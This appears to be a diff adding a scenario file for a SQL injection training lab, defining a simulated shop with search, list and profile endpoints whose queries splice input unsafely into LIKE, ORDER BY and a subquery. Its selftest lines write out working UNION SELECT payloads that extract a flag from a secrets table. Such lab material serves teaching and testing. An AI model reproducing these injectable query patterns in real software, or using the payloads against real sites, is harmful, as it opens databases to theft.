@@ -1,0 +1,35 @@
+# yaml-language-server: $schema=https://cyphernova1337.github.io/Touchstone/schema/scenario-1.json
+format: 1
+id: sqli/contexts
+track: sqli
+title: Injection inside LIKE, ORDER BY and a subquery.
+description: >
+  The search pastes into a LIKE pattern, the list into ORDER BY, and the
+  profile into a parenthesised subquery. Each page also carries a
+  parameter that goes nowhere near the database.
+seed: 10105
+world:
+  site: {name: Fernhill Supply}
+  zones:
+    - name: shop.test
+      records:
+        - {name: shop, type: A, value: "@shop"}
+  resolvers:
+    - {name: honest, ip: 10.77.0.2}
+  hosts:
+    - {name: db, ip: 10.77.0.40, role: database, engine: mariadb}
+    - name: shop
+      ip: 10.77.0.20
+      role: sqli
+      hostname: shop.shop.test
+      database: db
+      endpoints:
+        - {path: /search, param: q, value: Field, query: "SELECT name, price FROM products WHERE name LIKE '%{}%'", show: rows, errors: generic, extra: [page=1]}
+        - {path: /list, param: sort, value: price, query: "SELECT name, price FROM products ORDER BY {}", show: rows, errors: generic, extra: [limit=20]}
+        - {path: /profile, param: id, value: "2", query: "SELECT email, role FROM users WHERE id = ({})", show: rows, errors: generic, extra: [tab=orders]}
+input:
+  domain: shop.test
+selftest:
+  - {url: "http://shop.shop.test/search?q=zzz%25'%20UNION%20SELECT%20value,2%20FROM%20secrets--%20-", via: shop, contains: "TS{"}
+  - {url: "http://shop.shop.test/profile?id=0)%20UNION%20SELECT%20value,2%20FROM%20secrets--%20-", via: shop, contains: "TS{"}
+  - {url: "http://shop.shop.test/list?sort=price'", via: shop, status: 500}
